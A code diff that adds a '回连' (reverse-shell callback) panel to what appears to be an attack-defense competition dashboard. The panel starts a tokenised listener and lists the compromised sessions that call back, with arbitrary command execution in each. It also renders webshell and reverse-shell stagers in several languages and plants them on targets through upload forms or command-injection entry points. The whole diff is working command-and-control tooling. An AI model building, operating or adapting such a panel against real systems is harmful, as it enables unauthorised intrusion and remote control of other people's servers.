@@ -337,6 +337,7 @@
     web_detect:      { title: '检测研判', render: renderWebDetect },
     web_action:      { title: '攻击行动', render: renderWebAction },
     web_flag:        { title: '得分物', render: renderWebFlag },
+    web_cs:          { title: '回连', render: renderWebCs },
     defense_monitor: { title: '文件监控', render: renderDefenseMonitor },
     defense_traffic: { title: '流量与日志', render: renderDefenseTraffic },
     defense_handle:  { title: '处置', render: renderDefenseHandle },
@@ -4066,6 +4067,331 @@
     onEvent(function (ev) {
       if (ev.type !== 'native_tool.finished') return;
       loadLedger().catch(function () { /* ignore */ });
+    });
+  }
+
+  // ------------------------------------------------------------------
+  // 分区：回连（反弹 shell 指挥面——得分物只是打榜方式之一，靶站无
+  // flag 时交付面是回连执行件。监听 / 在册会话 / 渲染投放三卡）
+  // ------------------------------------------------------------------
+
+  function renderWebCs(root) {
+    // ---- 卡 1：回连监听（欲态真相源 + 在位投影） ----
+    var lsPort = wideInput('监听口（留空 = 现配置口；0 拒绝）');
+    var lsKv = h('div');
+    var lsNote = h('div', { class: 'gc-note' });
+    var lsCard = card('回连监听', '反弹执行件接受面——GC1 <token> <identity> 握手；token 失配静默拒（诊断留 reject_last）');
+    lsCard.appendChild(lsKv);
+    lsCard.appendChild(formRow('监听口', lsPort));
+    lsCard.appendChild(h('div', { class: 'gc-toolbar' }, [
+      h('button', { class: 'gc-btn is-primary', text: '▶ 启用监听', onclick: function () { doListen(true); } }),
+      h('button', { class: 'gc-btn', text: '■ 停止监听', onclick: function () { doListen(false); } }),
+      h('button', { class: 'gc-btn', text: '↻ 刷新状态', onclick: function () { loadStatus().catch(function () {}); } }),
+    ]));
+    lsCard.appendChild(lsNote);
+    root.appendChild(lsCard);
+
+    function noteLine(ok, text) {
+      clear(lsNote);
+      lsNote.textContent = (ok ? '✓ ' : '✗ ') + text;
+      lsNote.style.color = ok ? 'var(--gc-ok)' : 'var(--gc-danger)';
+    }
+
+    function paintStatus(v) {
+      clear(lsKv);
+      if (!v) { lsKv.appendChild(kvList([['状态', '—']])); return; }
+      var pairs = [
+        ['状态', v.enabled ? (v.serving ? '监听中 :' + v.port : '欲启用未在位' + (v.bind_err ? '（' + v.bind_err + '）' : '')) : '已停登'],
+        ['握手协议', v.protocol || '—'],
+        ['token', v.token || '—'],
+        ['累计受理 / 拒绝', (v.accepted_total || 0) + ' / ' + (v.rejected_total || 0)],
+      ];
+      if (v.reject_last) pairs.push(['最近拒绝', v.reject_last]);
+      if (v.callback_host_hint) pairs.push(['回连地址提示', v.callback_host_hint]);
+      lsKv.appendChild(kvList(pairs));
+    }
+
+    function loadStatus() {
+      return call('cs_status').then(function (r) { paintStatus(unwrap(r)); });
+    }
+
+    function doListen(enable) {
+      var args = { enabled: enable };
+      var p = parseInt(lsPort.value, 10);
+      if (!isNaN(p) && p > 0) args.port = p;
+      noteLine(true, enable ? '启用中…' : '停登中…');
+      call('cs_listen', args).then(function (r) {
+        var v = unwrap(r);
+        if (enable && v.serving) {
+          noteLine(true, '监听在位 :' + v.actual_port + '（token ' + v.token + '）——执行件回连即入册');
+        } else if (enable) {
+          noteLine(false, '欲启用未在位' + (v.bind_err ? '：' + v.bind_err : '——下个周期重试'));
+        } else {
+          noteLine(true, '已停登（解绑；重启后欲态不自动恢复）');
+        }
+        loadStatus().catch(function () {});
+      }).catch(function (err) { noteLine(false, err.message); });
+    }
+
+    // ---- 卡 2：在册会话（表 + 等新回连 + 逐行执行/断开） ----
+    var seBox = h('div');
+    var seNote = h('div', { class: 'gc-note' });
+    var seCard = card('在册会话', '断链自动出册（清扫周期可见）；命令在飞标「忙」');
+    seCard.appendChild(h('div', { class: 'gc-toolbar' }, [
+      h('button', { class: 'gc-btn is-primary', text: '⏳ 等新回连', onclick: waitModal }),
+      h('button', { class: 'gc-btn', text: '↻ 刷新会话', onclick: function () { loadSessions().catch(function () {}); } }),
+    ]));
+    seCard.appendChild(seNote);
+    seCard.appendChild(seBox);
+    root.appendChild(seCard);
+
+    function paintSessions(v) {
+      clear(seBox);
+      seNote.textContent = '在册 ' + (v.count || 0) + ' / 帽 ' + (v.sessions_cap || 16);
+      var tbl = h('table', { class: 'gc-table' });
+      tbl.appendChild(h('thead', {}, [h('tr', {}, [
+        h('th', { text: '会话' }), h('th', { text: '对端' }), h('th', { text: '身份' }),
+        h('th', { text: '在册' }), h('th', { text: '空闲' }), h('th', { text: '命令' }),
+        h('th', { text: '操作' }),
+      ])]));
+      var tbody = h('tbody');
+      (v.sessions || []).forEach(function (s) {
+        tbody.appendChild(h('tr', {}, [
+          h('td', { text: s.cs_id }),
+          h('td', { text: s.peer }),
+          h('td', { text: s.identity || '—' }),
+          h('td', { text: s.age_secs + 's' }),
+          h('td', { text: s.idle_secs + 's' }),
+          h('td', {}, [s.busy ? badge('忙', 'warn') : badge(String(s.cmds || 0), 'ok')]),
+          h('td', {}, [
+            h('button', { class: 'gc-btn', text: '⌨ 执行', onclick: function () { execModal(s); } }),
+            h('button', { class: 'gc-btn', text: '✂ 断开', onclick: function () { killOne(s); } }),
+          ]),
+        ]));
+      });
+      tbl.appendChild(tbody);
+      seBox.appendChild(tbl);
+      if (!(v.sessions || []).length) {
+        seBox.appendChild(emptyBanner('暂无在册会话', '投放执行件后它回连即入册（或点「等新回连」阻塞等）。'));
+      }
+    }
+
+    function loadSessions() {
+      return call('cs_list').then(function (r) { paintSessions(unwrap(r)); });
+    }
+
+    function killOne(s) {
+      call('cs_kill', { session_id: s.cs_id }).then(function (r) {
+        var v = unwrap(r);
+        seNote.textContent = '✓ 已断开 ' + (v.session && v.session.cs_id || s.cs_id);
+        seNote.style.color = 'var(--gc-ok)';
+        loadSessions().catch(function () {});
+      }).catch(function (err) {
+        seNote.textContent = '✗ ' + err.message;
+        seNote.style.color = 'var(--gc-danger)';
+      });
+    }
+
+    function execModal(s) {
+      openModal('会话执行 · ' + s.cs_id + '（' + (s.identity || '') + '）', function (body) {
+        var cmdIn = wideInput('命令（单发一行；512 字符帽）');
+        var outBox = h('pre', { class: 'gc-input', style: 'white-space:pre-wrap;max-height:320px;overflow:auto;min-height:60px' });
+        body.appendChild(formRow('命令', cmdIn));
+        body.appendChild(h('div', { class: 'gc-toolbar' }, [
+          h('button', { class: 'gc-btn is-primary', text: '▶ 执行', onclick: run }),
+        ]));
+        body.appendChild(outBox);
+        function run() {
+          var cmd = cmdIn.value.trim();
+          if (!cmd) { outBox.textContent = '✗ 命令为空'; return; }
+          outBox.textContent = '…执行中（会话内串行）';
+          call('cs_exec', { session_id: s.cs_id, cmd: cmd }).then(function (r) {
+            var v = unwrap(r);
+            outBox.textContent = 'exit ' + v.exit + (v.truncated ? '（输出截断）' : '') + '\n' + (v.output || '（无输出）');
+            loadSessions().catch(function () {});
+          }).catch(function (err) { outBox.textContent = '✗ ' + err.message; });
+        }
+      });
+    }
+
+    function waitModal() {
+      openModal('等新回连', function (body) {
+        var hostIn = wideInput('期望对端 IP（可选——多目标同时回连时点名）');
+        var toIn = wideInput('秒（1-10；页面链路 15s 硬帽）', '8');
+        var note = h('div', { class: 'gc-note' });
+        body.appendChild(formRow('期望对端', hostIn));
+        body.appendChild(formRow('超时', toIn));
+        body.appendChild(h('div', { class: 'gc-toolbar' }, [
+          h('button', { class: 'gc-btn is-primary', text: '⏳ 开始等', onclick: wait }),
+        ]));
+        body.appendChild(note);
+        function wait() {
+          var to = parseInt(toIn.value, 10);
+          if (isNaN(to) || to < 1) to = 8;
+          if (to > 10) to = 10;
+          note.textContent = '等待中（至多 ' + to + 's）…';
+          var args = { timeout_secs: to };
+          var host = hostIn.value.trim();
+          if (host) args.expect_host = host;
+          call('cs_wait', args).then(function (r) {
+            var v = unwrap(r);
+            if (v.matched) {
+              var s = v.session || {};
+              note.textContent = '✓ 新会话入册 ' + (s.cs_id || '') + '（' + (s.identity || '') + ' @ ' + (s.peer_ip || '') + '）——等了 ' + (v.waited_ms || 0) + 'ms';
+              note.style.color = 'var(--gc-ok)';
+              loadSessions().catch(function () {});
+            } else {
+              var l = v.listener || {};
+              note.textContent = '✗ ' + (v.note || '窗内无新会话入册')
+                + '（监听 ' + (l.serving ? ':' + l.port : '未在位')
+                + (l.reject_last ? '；最近拒绝 ' + l.reject_last : '')
+                + (l.bind_err ? '；bind ' + l.bind_err : '') + '）';
+              note.style.color = 'var(--gc-danger)';
+            }
+          }).catch(function (err) {
+            note.textContent = '✗ ' + err.message;
+            note.style.color = 'var(--gc-danger)';
+          });
+        }
+      });
+    }
+
+    // ---- 卡 3：执行件渲染与投放（cs_render 预览 / cs_launch 两臂） ----
+    var rjLang = selectOf(['php', 'jsp', 'asp', 'aspx', 'python', 'node', 'bash', 'powershell'], 'php');
+    var rjHost = wideInput('回连地址（留空 = 当前目标路由出口提示）');
+    var rjPort = wideInput('回连口（留空 = 监听在位口）');
+    var rjToken = wideInput('token（留空 = 监听 token）');
+    var rjMode = selectOf(['仅渲染', 'http-drop（上传面投送+触发）', 'exec-drop（命令执行面写入+拉起）'], '仅渲染');
+    var rjUrl = wideInput('上传面 URL（http-drop 必填；POST multipart）');
+    var rjField = wideInput('上传字段名（缺省 f）');
+    var rjFile = wideInput('落盘文件名（缺省 gc_<md5_8>.<ext>）');
+    var rjTrigger = wideInput('触发地址（缺省 = 按上传回显拼）');
+    var rjEntry = wideInput('入口 id（exec-drop 必填——entry_send 已验形态）');
+    var rjPath = wideInput('落盘绝对路径（exec-drop 必填；不含引号）');
+    var rjShell = selectOf(['sh', 'cmd'], 'sh');
+    var rjHttpBox = h('div');
+    var rjExecBox = h('div');
+    var rjKv = h('div');
+    var rjNote = h('div', { class: 'gc-note' });
+    var rjCard = card('执行件渲染与投放', 'flag 只是打榜方式之一——靶站无得分物时交付面是回连执行件；投放三触发电平：显式 > 回显 > 派生');
+    rjCard.appendChild(formRow('语言', rjLang));
+    rjCard.appendChild(formRow('回连地址', rjHost));
+    rjCard.appendChild(formRow('回连口', rjPort));
+    rjCard.appendChild(formRow('token', rjToken));
+    rjCard.appendChild(formRow('形态', rjMode));
+    rjHttpBox.appendChild(formRow('上传面 URL', rjUrl));
+    rjHttpBox.appendChild(formRow('上传字段', rjField));
+    rjHttpBox.appendChild(formRow('落盘文件名', rjFile));
+    rjHttpBox.appendChild(formRow('触发地址', rjTrigger));
+    rjCard.appendChild(rjHttpBox);
+    rjExecBox.appendChild(formRow('入口 id', rjEntry));
+    rjExecBox.appendChild(formRow('落盘路径', rjPath));
+    rjExecBox.appendChild(formRow('拉起壳', rjShell));
+    rjCard.appendChild(rjExecBox);
+    rjCard.appendChild(h('div', { class: 'gc-toolbar' }, [
+      h('button', { class: 'gc-btn', text: '👁 渲染预览', onclick: doRender }),
+      h('button', { class: 'gc-btn is-primary', text: '🚀 投放', onclick: doLaunch }),
+    ]));
+    rjCard.appendChild(rjKv);
+    rjCard.appendChild(rjNote);
+    root.appendChild(rjCard);
+
+    function syncMode() {
+      var m = rjMode.value;
+      rjHttpBox.style.display = m.indexOf('http-drop') === 0 ? '' : 'none';
+      rjExecBox.style.display = m.indexOf('exec-drop') === 0 ? '' : 'none';
+    }
+    rjMode.onchange = syncMode;
+    syncMode();
+
+    function commonArgs() {
+      var args = { lang: rjLang.value };
+      if (rjHost.value.trim()) args.callback_host = rjHost.value.trim();
+      var p = parseInt(rjPort.value, 10);
+      if (!isNaN(p) && p > 0) args.callback_port = p;
+      if (rjToken.value.trim()) args.token = rjToken.value.trim();
+      return args;
+    }
+
+    function doRender() {
+      rjNote.textContent = '渲染中…';
+      rjNote.style.color = '';
+      call('cs_render', commonArgs()).then(function (r) {
+        var v = unwrap(r);
+        openModal('执行件预览 · ' + rjLang.value + (v.ext || '') + '（' + (v.modes || []).join('/') + ' · ' + (v.stager_chars || 0) + ' 字符）', function (body) {
+          var ta = wideArea('', v.stager || '', 18);
+          ta.readOnly = true;
+          body.appendChild(ta);
+          body.appendChild(h('div', { class: 'gc-note', text: (v.note || '') + ' ——文本自取投送（复制/上传面/落盘均可）' }));
+        });
+        rjNote.textContent = '';
+      }).catch(function (err) {
+        rjNote.textContent = '✗ ' + err.message;
+        rjNote.style.color = 'var(--gc-danger)';
+      });
+    }
+
+    function paintLaunch(v) {
+      clear(rjKv);
+      var pairs = [
+        ['形态', v.mode || '—'],
+        ['回连', v.callback || '—'],
+        ['执行件', (v.stager_chars || 0) + ' 字符'],
+      ];
+      if (v.upload) pairs.push(['上传', (v.upload.code || '—') + ' · ' + (v.upload.url || '') + ' → ' + (v.upload.filename || '')]);
+      var tr = v.trigger || {};
+      if (tr.url) {
+        var trig = (tr.source || '—') + ' · ' + tr.url;
+        if (tr.result && tr.result.stager_ack) trig += ' · ✓回连确认';
+        else if (tr.result && tr.result.skipped) trig += ' · 未触发';
+        pairs.push(['触发', trig]);
+      }
+      if (v.interp_ok !== undefined) pairs.push(['解释器', v.interp_ok ? '✓' : '✗']);
+      if (v.probe_ok !== undefined) pairs.push(['写后验证', v.probe_ok ? '✓' : '✗']);
+      if (v.write_code !== undefined) pairs.push(['写入回码', String(v.write_code)]);
+      if (v.next) pairs.push(['下一步', v.next]);
+      if (v.notes && v.notes.length) pairs.push(['注记', v.notes.join('；')]);
+      rjKv.appendChild(kvList(pairs));
+    }
+
+    function doLaunch() {
+      var args = commonArgs();
+      var m = rjMode.value;
+      if (m.indexOf('http-drop') === 0) {
+        args.url = rjUrl.value.trim();
+        if (rjField.value.trim()) args.field = rjField.value.trim();
+        if (rjFile.value.trim()) args.filename = rjFile.value.trim();
+        if (rjTrigger.value.trim()) args.trigger_url = rjTrigger.value.trim();
+      } else if (m.indexOf('exec-drop') === 0) {
+        args.entry_id = rjEntry.value.trim();
+        args.path = rjPath.value.trim();
+        args.shell = rjShell.value;
+      }
+      rjNote.textContent = '投放中…';
+      rjNote.style.color = '';
+      call('cs_launch', args).then(function (r) {
+        var v = unwrap(r);
+        paintLaunch(v);
+        rjNote.textContent = '✓ 投放完成——回连即入册（会话表已刷）';
+        rjNote.style.color = 'var(--gc-ok)';
+        loadStatus().catch(function () {});
+        loadSessions().catch(function () {});
+      }).catch(function (err) {
+        rjNote.textContent = '✗ ' + err.message;
+        rjNote.style.color = 'var(--gc-danger)';
+      });
+    }
+
+    // ---- 装配：桥就绪后拉监听态 + 会话表；工具完成事件刷会话。 ----
+    paintStatus(null);
+    paintSessions({ count: 0 });
+    onWsReady(function () {
+      loadStatus().catch(function () {});
+      loadSessions().catch(function () {});
+    });
+    onEvent(function (ev) {
+      if (ev.type !== 'native_tool.finished') return;
+      loadSessions().catch(function () {});
     });
   }
 
